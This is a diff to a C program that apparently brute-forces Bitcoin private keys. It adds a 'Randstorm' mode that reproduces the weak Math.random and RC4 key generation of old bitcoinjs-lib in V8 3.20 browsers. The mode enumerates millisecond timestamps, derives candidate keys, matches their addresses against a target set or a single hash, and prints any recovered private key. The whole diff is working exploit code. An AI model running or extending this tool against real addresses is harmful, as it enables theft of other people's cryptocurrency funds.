@@ -503,6 +503,138 @@ static void h160_to_p2pkh(const unsigned char *h, char *out, unsigned char ver) 
     b58enc(payload, 25, out);
 }
 
+/* =====================================================================
+ * Randstorm: bitcoinjs-lib 0.1.3 JSBN SecureRandom fed by V8 3.20
+ * Math.random().
+ *
+ * V8 3.20.17 src/v8.cc seed_random() draws the per-context MWC state
+ * from libc random(); src/platform-win32.cc OS::SetUp() seeds the CRT
+ * with srand((unsigned)TimeCurrentMillis()) once per process, and
+ * random()==rand() there.  So state = first two MSVC rand() outputs
+ * after srand(start_ms).  (Linux used Ticks()^pid, not wall clock.)
+ *
+ * JSBN fills a 256-byte pool from Math.floor(65536*Math.random())
+ * (high byte then low), XORs Date.getTime() into pool[0..3] when the
+ * pool is built and again into pool[4..7] at first getByte(), then
+ * RC4s the pool.  getBigRandom(n) = BigInteger(256, rng).mod(n-1)+1
+ * consumes 33 RC4 bytes and drops byte 0.  bitcoinjs 0.1.3 default
+ * is uncompressed (ECKey.compressByDefault = false).
+ * ===================================================================== */
+static int g_rs_win = 1;          /* 1 = MSVC rand(), 0 = glibc random() */
+static int g_rs_skiprand = 0;     /* rand()/random() draws to skip */
+static int g_rs_skipmath = 0;     /* Math.random() draws to skip */
+static uint32_t g_rs_d0 = 0;      /* pool-build time offset from seed */
+static uint32_t g_rs_d1 = 0;      /* getByte time offset from seed */
+static uint64_t g_rs_base = 1393635661000ULL;
+static int g_rs_tgt_on = 0;
+static unsigned char g_rs_tgt[20];
+
+static void rs_rc4(const unsigned char *key, int klen, unsigned char *out, int n) {
+    unsigned char S[256];
+    int i, j = 0;
+    for (i = 0; i < 256; i++) S[i] = (unsigned char)i;
+    for (i = 0; i < 256; i++) {
+        j = (j + S[i] + key[i % klen]) & 255;
+        unsigned char t = S[i]; S[i] = S[j]; S[j] = t;
+    }
+    i = 0; j = 0;
+    for (int k = 0; k < n; k++) {
+        i = (i + 1) & 255;
+        j = (j + S[i]) & 255;
+        unsigned char t = S[i]; S[i] = S[j]; S[j] = t;
+        out[k] = S[(t + S[i]) & 255];
+    }
+}
+
+static void rs_sub32(unsigned char *a, const unsigned char *b) {
+    int borrow = 0;
+    for (int i = 31; i >= 0; i--) {
+        int d = (int)a[i] - (int)b[i] - borrow;
+        if (d < 0) { d += 256; borrow = 1; } else borrow = 0;
+        a[i] = (unsigned char)d;
+    }
+}
+
+static void rs_glibc_state2(uint32_t seed, int skip, uint32_t *s0, uint32_t *s1) {
+    uint32_t r[31]; int f = 3, rr = 0;
+    r[0] = seed;
+    for (int i = 1; i < 31; i++) {
+        uint32_t x = r[i - 1];
+        int64_t hi = (int64_t)x / 127773, lo = (int64_t)x % 127773;
+        int64_t w = 16807 * lo - 2836 * hi;
+        if (w < 0) w += 2147483647;
+        r[i] = (uint32_t)w;
+    }
+    for (int k = 0; k < 310 + skip; k++) {
+        uint32_t v = r[f] + r[rr]; r[f] = v;
+        f = (f + 1) % 31; rr = (rr + 1) % 31;
+    }
+    { uint32_t v = r[f] + r[rr]; r[f] = v; f = (f + 1) % 31; rr = (rr + 1) % 31; *s0 = v >> 1; }
+    { uint32_t v = r[f] + r[rr]; r[f] = v; f = (f + 1) % 31; rr = (rr + 1) % 31; *s1 = v >> 1; }
+}
+
+static void rs_fill(uint32_t seed, unsigned char *pool) {
+    uint32_t s0, s1;
+    if (g_rs_win) {
+        uint32_t st = seed;
+        for (int i = 0; i < g_rs_skiprand; i++) st = st * 214013u + 2531011u;
+        st = st * 214013u + 2531011u; s0 = (st >> 16) & 0x7fff;
+        st = st * 214013u + 2531011u; s1 = (st >> 16) & 0x7fff;
+    } else {
+        rs_glibc_state2(seed, g_rs_skiprand, &s0, &s1);
+    }
+    int total = 128 + g_rs_skipmath;
+    for (int k = 0; k < total; k++) {
+        s0 = 18273u * (s0 & 0xFFFF) + (s0 >> 16);
+        s1 = 36969u * (s1 & 0xFFFF) + (s1 >> 16);
+        uint32_t v = (s0 << 14) + (s1 & 0x3FFFF);
+        if (k >= g_rs_skipmath) {
+            uint32_t t = (v >> 16) & 0xFFFF;
+            int o = 2 * (k - g_rs_skipmath);
+            pool[o] = (unsigned char)(t >> 8);
+            pool[o + 1] = (unsigned char)(t & 0xFF);
+        }
+    }
+}
+
+static void rs_key(uint64_t ts, unsigned char *out32) {
+    static const unsigned char NM1[32] = {
+        0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xff,0xfe,
+        0xba,0xae,0xdc,0xe6,0xaf,0x48,0xa0,0x3b,0xbf,0xd2,0x5e,0x8c,0xd0,0x36,0x41,0x40
+    };
+    unsigned char pool[256], ks[33], v[32];
+    rs_fill((uint32_t)ts, pool);
+    uint32_t t0 = (uint32_t)ts + g_rs_d0;
+    uint32_t t1 = (uint32_t)ts + g_rs_d1;
+    pool[0] ^= (unsigned char)(t0);       pool[1] ^= (unsigned char)(t0 >> 8);
+    pool[2] ^= (unsigned char)(t0 >> 16); pool[3] ^= (unsigned char)(t0 >> 24);
+    pool[4] ^= (unsigned char)(t1);       pool[5] ^= (unsigned char)(t1 >> 8);
+    pool[6] ^= (unsigned char)(t1 >> 16); pool[7] ^= (unsigned char)(t1 >> 24);
+    rs_rc4(pool, 256, ks, 33);
+    memcpy(v, ks + 1, 32);
+    if (memcmp(v, NM1, 32) >= 0) rs_sub32(v, NM1);
+    for (int i = 31; i >= 0; i--) { if (++v[i]) break; }
+    memcpy(out32, v, 32);
+}
+
+static void check_priv_rs(secp256k1_context *ctx, uint64_t ts, const unsigned char *k) {
+    secp256k1_pubkey pub;
+    if (!secp256k1_ec_pubkey_create(ctx, &pub, k)) return;
+    for (int comp = 1; comp >= 0; comp--) {
+        unsigned char ser[65], h[20]; size_t pl = comp ? 33 : 65;
+        secp256k1_ec_pubkey_serialize(ctx, ser, &pl, &pub,
+            comp ? SECP256K1_EC_COMPRESSED : SECP256K1_EC_UNCOMPRESSED);
+        hash160(ser, pl, h);
+        if (set_has(h) || (g_rs_tgt_on && memcmp(h, g_rs_tgt, 20) == 0)) {
+            char kh[65], hh[41];
+            hex(k, 32, kh); hex(h, 20, hh);
+            printf("%llu\trsjs%s\t%s\t%s\n", (unsigned long long)ts,
+                   comp ? "c" : "u", kh, hh);
+            fflush(stdout);
+        }
+    }
+}
+
 static void report(uint32_t seed, const char *path, const unsigned char *k, const unsigned char *h) {
     char kh[65], hh[41];
     hex(k, 32, kh); hex(h, 20, hh);
@@ -714,6 +846,27 @@ int main(int argc, char **argv) {
      * BIP32 seed (HMAC-SHA512 "Bitcoin seed") without any derivation. */
     int is_twmk = strcmp(argv[1], "twmk") == 0;
     int is_simple = is_direct || is_mk || lcg_direct || glibc_direct || java_direct || php_direct || is_phpco || mtlow_direct || msvc_direct || net_direct || is_twmk;
+    /* Randstorm / bitcoinjs-lib 0.1.3 (V8 3.20 Math.random).  RS_* env
+     * selects the browser model; start/count index into RS_BASE ms. */
+    int is_rsjs = strncmp(argv[1], "rsjs", 4) == 0;
+    if (is_rsjs) {
+        const char *e;
+        if ((e = getenv("RS_WIN")) && *e) g_rs_win = atoi(e);
+        if ((e = getenv("RS_D0")) && *e) g_rs_d0 = (uint32_t)strtoul(e, 0, 0);
+        if ((e = getenv("RS_D1")) && *e) g_rs_d1 = (uint32_t)strtoul(e, 0, 0);
+        if ((e = getenv("RS_SKIPRAND")) && *e) g_rs_skiprand = atoi(e);
+        if ((e = getenv("RS_SKIPMATH")) && *e) g_rs_skipmath = atoi(e);
+        if ((e = getenv("RS_BASE")) && *e) g_rs_base = strtoull(e, 0, 0);
+        if ((e = getenv("RS_TARGET")) && strlen(e) >= 40) {
+            for (int i = 0; i < 20; i++) {
+                int hi = e[2*i], lo = e[2*i+1];
+                hi = (hi <= '9') ? hi - '0' : (hi | 32) - 'a' + 10;
+                lo = (lo <= '9') ? lo - '0' : (lo | 32) - 'a' + 10;
+                g_rs_tgt[i] = (unsigned char)((hi << 4) | lo);
+            }
+            g_rs_tgt_on = 1;
+        }
+    }
     uint64_t start = is_words ? 0 : strtoull(argv[2], 0, 0);
     uint64_t count = is_words ? 0 : strtoull(argv[3], 0, 0);
     int eb = (argc > 4) ? atoi(argv[4]) : 32;
@@ -959,6 +1112,14 @@ int main(int argc, char **argv) {
                     snprintf(tag, sizeof(tag), "%s%d", phpall_new ? "phpalln" : "phpall", off);
                     check_priv(ctx, s, tag, kk);
                 }
+                done++;
+                continue;
+            }
+            if (is_rsjs) {
+                uint64_t ts = g_rs_base + (start + j);
+                unsigned char kk[32];
+                rs_key(ts, kk);
+                check_priv_rs(ctx, ts, kk);
                 done++;
                 continue;
             }
